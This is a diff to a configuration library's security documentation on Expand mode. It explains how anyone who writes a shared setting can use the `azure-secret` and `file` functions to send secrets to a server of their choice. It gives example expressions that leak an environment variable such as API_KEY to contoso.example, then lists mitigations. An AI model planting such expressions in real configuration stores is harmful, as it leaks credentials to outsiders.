@@ -23,13 +23,22 @@ In Expand mode, everybody who can write a configuration source can use your func
 
 For example, an application reads settings from a shared remote store. Another person writes `~{env(DB_PWD)}` or `~{1pass(op://dev/retail/password)}` into the store. Your application replaces it on your machine. When the key is an address, your secret can go to that address.
 
+No function runs a command from a setting. But two functions go to the place that a setting names:
+
+- `azure-secret` calls any https address. `~{azure-secret(https://contoso.example, ~{env(API_KEY)})}` sends the variable to this server as the name of a secret, when it has only letters, digits and `-`.
+- `file` opens network paths. On Windows, `~{file(\\contoso.example\share\~{env(API_KEY)})}` sends the variable to this server as the name of a file. Windows can also offer your login to the server.
+
+So whoever writes a setting can send the result of another function to a server of their choice. This works with every key, also with one that your code never reads, because the start of a host reads all values.
+
+What to do:
+
 - Give the write rights of such a store only to people who may change your code.
 - Or leave this source out in development.
+- Add only the extensions that you use. Without `AzureExtension` there is no `azure-secret`, and without `EnvironmentExtension` there is no `file` and no `env`.
 - Do not call `ExpandEverywhere()` in an application that reads a store with other writers.
+- Do not add your own function that runs any command or calls any address: everybody who can write a setting could use it.
 
-The library has no function that runs any command, calls any address or gives a random value. Do not add one: everybody who can write a setting could use it.
-
-The result of a function is never searched for expressions. So a password that contains `~{...}` starts nothing.
+The result of a function is never searched for expressions. So a password that contains `~{...}` starts nothing. This is not true for [two chained configurations](../builder.md#chained-configurations) that both have expressions.
 
 ## What is never shown
 
